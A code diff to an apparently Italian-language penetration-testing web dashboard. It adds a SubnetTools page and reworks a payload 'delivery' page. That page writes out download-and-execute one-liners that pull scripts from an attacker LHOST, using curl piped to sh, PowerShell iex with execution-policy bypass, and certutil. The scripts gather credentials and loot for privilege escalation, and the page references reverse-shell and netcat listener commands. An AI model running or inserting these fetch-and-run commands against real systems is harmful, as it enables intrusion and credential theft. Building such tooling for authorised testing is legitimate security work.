@@ -1017,6 +1017,8 @@ def _base_html(title: str, body: str, active: str = "") -> str:
     nav_html += f'<a href="/burp"{burp_cls}>BURP</a>'
     report_cls = ' class="active"' if active == "report" else ""
     nav_html += f'<a href="/report"{report_cls}>Report</a>'
+    st_cls = ' class="active"' if active == "subnettools" else ""
+    nav_html += f'<a href="/subnettools"{st_cls}>SubnetTools</a>'
 
     return f"""<!DOCTYPE html>
 <html lang="it"><head>
@@ -3609,6 +3611,19 @@ loadData();
     return _base_html(f"Wizard — {client_e}", body, active="report")
 
 
+def _subnettools_raw() -> str:
+    f = PROJECT_ROOT / "assets" / "subnettools.html"
+    return f.read_text(encoding="utf-8", errors="replace")
+
+
+def _page_subnettools() -> str:
+    body = """<div style="padding:0;height:calc(100vh - 49px);display:flex;flex-direction:column">
+<iframe src="/subnettools/raw" title="SubnetTools"
+  style="flex:1;width:100%;border:0;background:#fff"></iframe>
+</div>"""
+    return _base_html("SubnetTools", body, active="subnettools")
+
+
 def _page_pet() -> str:
     import json as _json
     from lib.pet import (
@@ -4541,7 +4556,7 @@ def _page_delivery() -> str:
         port = _server.server_address[1]
         base = f"http://{_lhost}:{port}"
     else:
-        base = "http://&lt;LHOST&gt;:2727"
+        base = "http://<LHOST>:2727"
 
     ps_oneliner = 'powershell -nop -c "' + REVSHELL_PS.format(
         lhost=_lhost, lport=_lport).strip() + '"'
@@ -4589,26 +4604,26 @@ def _page_delivery() -> str:
          f"Prerequisito: <code>nc -lvnp {_lport}</code> e <code>python</code> installato sul target Windows (cmd.exe o PowerShell)"),
     ]
     enum_endpoints = [
-        ("static/linseal.sh", "LinSeal", "Enumerazione Linux leggera — alternativa a linpeas, zero broken pipe. Opzioni: ?o salva output, ?ol output+loot, ?ols silenzioso+loot",
-         f"curl {base}/linseal?ol | sh",
-         "Nessun prerequisito — POSIX sh puro",
-         [],
-         "Script POSIX — solo Linux. Su Windows usa WinSeal (card qui sotto).",
-         "lin"),
-        ("static/winseal.ps1", "WinSeal", "Enumerazione Windows per privilege escalation — alternativa leggera a winpeas in PowerShell puro (nessun .exe da caricare). Check: privilegi pericolosi, servizi (unquoted/writable/modificabili), task, autorun, credenziali, AlwaysInstallElevated, difese. Opzioni: ?o salva output, ?ol output+loot, ?ols silenzioso+loot",
-         None,
-         "Solo Windows — su Linux usa LinSeal (card qui sopra).",
-         [f'powershell -ep bypass -c "iex(iwr {base}/winseal?ol -UseBasicParsing)"',
-          f'certutil -urlcache -split -f {base}/winseal.ps1 winseal.ps1 && powershell -ep bypass -File winseal.ps1 -o -l'],
-         "Prerequisito: PowerShell 2.0+ (presente da Windows 7 in poi) — nessuna dipendenza. Il 1° comando esegue in memoria via /winseal, il 2° scarica lo script e gira anche da cmd.exe",
-         "win"),
         ("static/slrecon.sh", "SLRecon", "Recon automatica: nmap 2-step, web enum, service enum, report. Opzioni: ?o salva, ?ol output+loot, ?ols silenzioso+loot",
          f"curl {base}/slrecon?ol | sh -s -- TARGET",
          "Prerequisito: <code>nmap</code> installato sul target",
          [],
-         "Script POSIX — solo Linux. Su Windows usa WinSeal (card qui sopra).",
+         "Script POSIX — solo Linux. Su Windows usa WinSeal (card qui sopra, toggle WIN).",
          "lin"),
     ]
+    seal_card = f"""<div class="delivery-card">
+<div class="dc-header"><span class="dc-endpoint">/linseal</span><span class="dc-endpoint">/winseal</span><span class="dc-title">LinSeal / WinSeal</span>{_os_toggle()}</div>
+<div class="dc-desc">Enumerazione leggera per privilege escalation — alternativa a linpeas/winpeas, zero dipendenze, zero broken pipe. WinSeal include <b>recon file sospetti con preview del contenuto</b> (credenziali, config, chiavi) e check su privilegi, servizi, task, autorun, difese. Opzioni: <code>?o</code> salva output, <code>?ol</code> output+loot, <code>?ols</code> silenzioso+loot.</div>
+<div class="dc-lin">
+{_cmd_row(f"curl {base}/linseal?ol | sh")}
+<div class="dc-prereq">Nessun prerequisito — POSIX sh puro</div>
+</div>
+<div class="dc-win" style="display:none">
+{_cmd_row(f'powershell -ep bypass -c "iex(iwr {base}/winseal?ol -UseBasicParsing)"')}
+{_cmd_row(f"certutil -urlcache -split -f {base}/winseal.ps1 winseal.ps1 && powershell -ep bypass -File winseal.ps1 -o -l")}
+<div class="dc-prereq">Prerequisito: PowerShell 2.0+ (presente da Windows 7 in poi) — nessuna dipendenza. Il 1° comando esegue in memoria via /winseal, il 2° scarica lo script e gira anche da cmd.exe</div>
+</div>
+</div>\n"""
     for key, title, desc, curl_cmd, prereq, win_cmds, win_prereq in endpoints:
         win_body = "".join(_cmd_row(w) for w in win_cmds)
         if not win_body:
@@ -4625,7 +4640,7 @@ def _page_delivery() -> str:
 </div>
 </div>\n"""
 
-    enum_cards = ""
+    enum_cards = seal_card
     for key, title, desc, curl_cmd, prereq, win_cmds, win_prereq, def_os in enum_endpoints:
         if curl_cmd:
             lin_body = _cmd_row(curl_cmd)
@@ -5149,6 +5164,10 @@ class SlRequestHandler(http.server.BaseHTTPRequestHandler):
                 self._send_html(_page_delivery())
         elif path == "/loot":
             self._send_html(_page_loot())
+        elif path == "/subnettools":
+            self._send_html(_page_subnettools())
+        elif path == "/subnettools/raw":
+            self._send_html(_subnettools_raw())
         elif path == "/pet":
             self._send_html(_page_pet())
         elif path in {"/pet/minigame", "/minigame"}:
